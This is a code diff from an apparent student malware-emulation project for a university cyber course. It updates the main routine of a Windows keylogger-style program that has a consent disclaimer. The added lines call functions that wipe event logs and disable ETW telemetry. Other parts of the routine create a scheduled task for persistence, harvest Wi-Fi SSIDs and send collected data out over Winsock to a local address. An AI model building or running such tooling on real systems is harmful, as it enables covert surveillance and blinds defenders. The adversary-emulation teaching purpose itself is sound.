@@ -1,7 +1,7 @@
 #include <Windows.h>
 #include <thread>
 #include <iostream>
-#include "./defenseEvasion/evasion.h"
+#include "./defenseEvasion/evade.h"
 #include "./exfiltration/exfil.h"
 #include "./exfiltration/buffered_sender.h"
 #include "./exfiltration/winsockClient.h"
@@ -10,9 +10,9 @@
 #include "./keyboardListenerMabobberMadoodle/qwerty.h"
 
 BOOL disclaimer() {
-	int alert = MessageBox(NULL, L"This project was developed for the CYBER 344 BYU course and it is for educational use only. This project is not intended to be used for malicious purposes and the creators assumer no responsibilities for any damages or incidents that occur. By clicking 'yes' you agree with this statement and allow the program to run on this device. If 'no' is selected the program will terminate.", L"DISCLAIMER", MB_YESNO | MB_ICONWARNING | MB_TOPMOST);
+	int alert = MessageBoxW(NULL, L"This project was developed for the CYBER 344 BYU course and it is for educational use only. This project is not intended to be used for malicious purposes and the creators assumer no responsibilities for any damages or incidents that occur. By clicking 'yes' you agree with this statement and allow the program to run on this device. If 'no' is selected the program will terminate.", L"DISCLAIMER", MB_YESNO | MB_ICONWARNING | MB_TOPMOST);
 	if (alert == IDNO) {
-		MessageBox(NULL, L"Understood. The request will be honored.", L"HARMDS TERMINATE", MB_OK);
+		MessageBoxW(NULL, L"Understood. The request will be honored.", L"HARMDS TERMINATE", MB_OK);
 		return FALSE;
 	}
 	return TRUE;
@@ -90,10 +90,8 @@ int main(int argc, char* argv[]) {
 	OutputDebugStringW(L"[KD - HARMDS] Scheduled task created (T1053.005)\n");
 
 	// Modifies EventViewer's config
-	OutputDebugStringW(L"[KD - HARMDS] Event Log configuration is modified (T1685.001)\n");
-
-	// Waits till...
-	OutputDebugStringW(L"[KD - HARMDS] Event Log readiness condition reached\n");
+	eventWipe();
+	OutputDebugStringW(L"[KD - HARMDS] Event Logs were modified / removed (T1685.005)\n");
 
 	// ETW time - grabs information about connected wireless networks
 	OutputDebugStringW(L"[KD - HARMDS] Begining the ETW session to grab network SSIDs (T1218)");
@@ -121,9 +119,13 @@ int main(int argc, char* argv[]) {
 	CloseHandle(pi.hProcess);
 	CloseHandle(pi.hThread);
 
-	// Send information to out
-	OutputDebugStringW(L"[KD - HARMDS] Attempting to send information via WinSock to an IP (T1048)\n");
-  // Exfil with Winsock
+	// Modifying ETW
+	disableETW();
+	OutputDebugStringW(L"[KD - HARMDS] ETW has been tampered with (T1055.001, T1685)");
+
+	// Exfil with Winsock
+	OutputDebugStringW(L"[KD - HARMDS] Attempting to exfil information via WinSock to an IP (T1048.003)\n");
+
 	if (!InitializeWinsockClient("127.0.0.1", 9000)) {
 		return 1;
 	}
@@ -141,14 +143,14 @@ int main(int argc, char* argv[]) {
 	CloseWinsockClient();
 
 	// text. 
-	OutputDebugStringW(L"[KD - HARMDS] XXX\n");
+	OutputDebugStringW(L"[KD - HARMDS] Exfil sequence completed\n");
 
 	///////////////////////
 	// Shutdown sequence //
 	///////////////////////
 
 	// Shutdown sequence
-  if (etwThread.joinable()) { etwThread.join(); } // Add one of these for each thread you make if you do not call join before the shutdown sequence.
+  if (etwThread.joinable()) { etwThread.join(); }
 	StopEtwSession();
 	CloseHandle(hMutex);
 	OutputDebugStringW(L"[KD - HARMDS] Program is terminating\n");
